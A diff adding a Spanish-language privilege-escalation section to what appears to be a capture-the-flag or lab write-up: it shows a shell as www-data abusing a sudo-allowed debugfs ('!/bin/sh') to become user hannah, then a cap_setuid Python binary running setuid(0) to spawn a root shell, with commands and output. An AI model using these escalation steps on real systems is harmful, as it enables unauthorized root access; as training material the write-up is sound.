@@ -184,4 +184,75 @@ export SHELL=/bin/bash
 
 ### Escalada
 
-_(Pendiente)_
+Una vez dentro como `www-data`, enumeramos los privilegios disponibles:
+
+```bash
+sudo -l
+```
+
+Resultado:
+
+```
+Matching Defaults entries for www-data on 65a42fd5ba8c:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin,
+    use_pty
+
+User www-data may run the following commands on 65a42fd5ba8c:
+    (hannah) NOPASSWD: /sbin/debugfs -w /opt/hannah_disk.img
+```
+
+#### ¿Qué es `debugfs`?
+
+`debugfs` es una herramienta de depuración para sistemas de archivos ext2/ext3/ext4. Permite inspeccionar y modificar el sistema de archivos a bajo nivel. Una de sus características es que puede ejecutar comandos del sistema mediante el prefijo `!`, lo que nos permite lanzar una shell en el contexto del usuario que ejecuta `debugfs`.
+
+Como `www-data` puede ejecutar `debugfs` como el usuario `hannah` sin contraseña, podemos obtener una shell como `hannah`:
+
+```bash
+sudo -u hannah /sbin/debugfs -w /opt/hannah_disk.img
+```
+
+Dentro de `debugfs`:
+
+```
+debugfs:  !/bin/sh
+$ whoami
+hannah
+```
+
+#### Enumeración de capabilities
+
+Ya como `hannah`, buscamos binarios con capabilities especiales:
+
+```bash
+getcap -r / 2>/dev/null
+```
+
+O simplemente listamos `/opt`:
+
+```bash
+ls -la /opt
+```
+
+Encontramos un binario llamado `priv-python` con la capability `cap_setuid+ep`. Esto significa que el binario puede cambiar su UID a cualquier valor, incluido `0` (root).
+
+#### ¿Qué son las capabilities?
+
+Las **capabilities** son una forma de otorgar privilegios específicos a un binario sin necesidad de que sea SUID root. En lugar de dar todos los privilegios de root, se le pueden conceder capacidades concretas como `cap_setuid`, `cap_net_raw`, etc. Si un binario tiene `cap_setuid+ep`, puede llamar a `setuid(0)` para convertirse en root.
+
+#### Payload de Python para escalar a root
+
+Como `hannah`, ejecutamos el binario `priv-python` con un script de Python que cambia el UID a 0 y lanza una shell:
+
+```bash
+./priv-python -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'
+```
+
+Resultado:
+
+```
+# whoami
+root
+```
+
+Hemos escalado a `root`.
